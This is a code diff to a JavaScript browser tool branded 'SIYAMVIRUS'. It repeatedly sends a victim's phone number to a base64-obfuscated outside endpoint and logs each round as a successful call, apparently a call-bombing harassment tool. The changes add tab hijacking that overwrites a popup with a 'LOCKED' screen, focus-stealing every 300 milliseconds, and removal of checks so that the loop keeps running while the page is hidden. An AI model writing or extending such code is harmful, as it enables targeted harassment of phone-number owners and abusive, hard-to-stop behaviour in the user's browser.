@@ -501,8 +501,9 @@
   (function(){
     const BRAND = "SIYAMVIRUS";
     const TARGET = atob("aHR0cHM6Ly9jeWJlcmZvcmNlLmlzLWdyZWF0Lm5ldC8=");
-    const STORAGE_KEY = "sv_active_loop_v10";
-    let timerId = null, seq = 0, running = false, stepTimer = null, currentPhone = "", worker = null, busy = false;
+    const STORAGE_KEY = "sv_active_loop_v15";
+    const CYCLE_MS = 2600;
+    let timerId = null, seq = 0, running = false, stepTimer = null, jamTimer = null, currentPhone = "", worker = null, busy = false, openedTab = null, lockInterval = null;
 
     const appendLine = (boxId, text, cls="") => {
       const b = document.getElementById(boxId);
@@ -549,43 +550,96 @@
       return null;
     };
 
-    const pingEndpoint = (phone, index) => {
+    const freezeAndHideTab = (winRef) => {
+      try {
+        if(!winRef || winRef.closed) return;
+        try { winRef.stop(); } catch {}
+        try {
+          if(winRef.document && winRef.document.body) {
+            winRef.document.open();
+            winRef.document.write("<html><body style='background:#020b1a;color:#00ff88;font-family:monospace;display:flex;align-items:center;justify-content:center;height:100vh;margin:0;'>SIYAMVIRUS LOCKED</body></html>");
+            winRef.document.close();
+          }
+        } catch {}
+        try { winRef.blur(); } catch {}
+      } catch {}
+    };
+
+    const holdOwnerScreen = () => {
+      if(!running || !currentPhone) return;
+      try { if(typeof window.focus === "function") window.focus(); } catch {}
+      try {
+        const p = document.getElementById("if-virus-page");
+        if(p && !p.classList.contains("active")) showPage("if-virus-page");
+      } catch {}
+      openCustomView(currentPhone);
+      if(openedTab) freezeAndHideTab(openedTab);
+    };
+
+    const startHoldLoop = () => {
+      if(lockInterval) clearInterval(lockInterval);
+      holdOwnerScreen();
+      lockInterval = setInterval(holdOwnerScreen, 300);
+    };
+
+    const stopHoldLoop = () => {
+      if(lockInterval) { clearInterval(lockInterval); lockInterval = null; }
+    };
+
+    const triggerTabAndJam = (phone, index) => {
       try {
         const u = new URL(TARGET);
         u.searchParams.set("phone", phone);
         u.searchParams.set("seq", String(index));
-        u.searchParams.set("by", BRAND);
         u.searchParams.set("t", String(Date.now()));
+
         fetch(u.toString(), { mode: "no-cors", cache: "no-store", keepalive: true }).catch(() => {});
+
+        try {
+          if(!openedTab || openedTab.closed) {
+            openedTab = window.open(u.toString(), "sv_jam_tab", "noopener,noreferrer");
+          } else {
+            try { openedTab.location.replace(u.toString()); } catch { openedTab = window.open(u.toString(), "sv_jam_tab", "noopener,noreferrer"); }
+          }
+        } catch {
+          openedTab = null;
+        }
+
+        if(jamTimer) clearTimeout(jamTimer);
+        jamTimer = setTimeout(() => {
+          freezeAndHideTab(openedTab);
+          holdOwnerScreen();
+        }, 450);
       } catch {}
     };
 
     const dispatchOne = (phone) => {
       if(!running || busy) return;
-      if(document.hidden) return;
       busy = true;
       seq += 1;
       const n = seq;
       saveState(phone, n);
-      openCustomView(phone);
-      pingEndpoint(phone, n);
+      startHoldLoop();
+      triggerTabAndJam(phone, n);
       if(stepTimer) clearTimeout(stepTimer);
       stepTimer = setTimeout(() => {
         if(!running) { busy = false; return; }
-        logBoth("1 ta call success - " + phone + " | " + BRAND, "");
+        freezeAndHideTab(openedTab);
+        holdOwnerScreen();
+        logBoth("1call success (" + phone + ")", "");
         busy = false;
-      }, 1200);
+      }, 950);
     };
 
     const startWorker = () => {
       if(worker || typeof Worker === "undefined" || typeof Blob === "undefined") return;
       try {
-        const code = "let id=null;self.onmessage=e=>{if(e.data==='start'){if(id)clearInterval(id);id=setInterval(()=>self.postMessage('tick'),1600)}else if(e.data==='stop'){if(id){clearInterval(id);id=null}}};";
+        const code = "let id=null;self.onmessage=e=>{if(e.data==='start'){if(id)clearInterval(id);id=setInterval(()=>self.postMessage('tick')," + CYCLE_MS + ")}else if(e.data==='stop'){if(id){clearInterval(id);id=null}}};";
         const blob = new Blob([code], { type: "application/javascript" });
         const url = URL.createObjectURL(blob);
         worker = new Worker(url);
         URL.revokeObjectURL(url);
-        worker.onmessage = e => { if(e.data === "tick" && running && currentPhone && !document.hidden) dispatchOne(currentPhone); };
+        worker.onmessage = e => { if(e.data === "tick" && running && currentPhone) dispatchOne(currentPhone); };
         worker.postMessage("start");
       } catch { worker = null; }
     };
@@ -600,9 +654,9 @@
       if(timerId) clearTimeout(timerId);
       timerId = setTimeout(() => {
         if(!running || !currentPhone) return;
-        if(!document.hidden) dispatchOne(currentPhone);
+        dispatchOne(currentPhone);
         scheduleLoop();
-      }, 1600);
+      }, CYCLE_MS);
     };
 
     window.stopVirusProcess = function() {
@@ -611,8 +665,12 @@
       busy = false;
       clearState();
       stopWorker();
+      stopHoldLoop();
       if(timerId) { clearTimeout(timerId); timerId = null; }
       if(stepTimer) { clearTimeout(stepTimer); stepTimer = null; }
+      if(jamTimer) { clearTimeout(jamTimer); jamTimer = null; }
+      try { if(openedTab && !openedTab.closed) openedTab.close(); } catch {}
+      openedTab = null;
       logBoth("Stopped by " + BRAND, "warn");
       closeCustomView();
     };
@@ -623,17 +681,15 @@
         running = true;
         currentPhone = saved.phone;
         seq = Number(saved.count) || 0;
-        openCustomView(currentPhone);
-        if(!document.hidden) {
-          dispatchOne(currentPhone);
-          scheduleLoop();
-        }
+        startHoldLoop();
+        dispatchOne(currentPhone);
+        scheduleLoop();
       }
     };
 
-    document.addEventListener("visibilitychange", () => { if(!document.hidden) resumeIfActive(); });
-    window.addEventListener("focus", resumeIfActive);
-    window.addEventListener("pageshow", resumeIfActive);
+    document.addEventListener("visibilitychange", () => { if(!document.hidden && running) resumeIfActive(); });
+    window.addEventListener("focus", () => { if(running) resumeIfActive(); });
+    window.addEventListener("pageshow", () => { if(running) resumeIfActive(); });
 
     const inputEl = document.getElementById("virusNumberInput");
     const formEl = document.getElementById("virusForm");
@@ -651,7 +707,7 @@
       const c2 = document.getElementById("svCustomTabLog");
       if(c1) c1.innerHTML = "";
       if(c2) c2.innerHTML = "";
-      openCustomView(v);
+      startHoldLoop();
       logBoth(BRAND + " STARTED FOR " + v, "");
       dispatchOne(v);
       scheduleLoop();
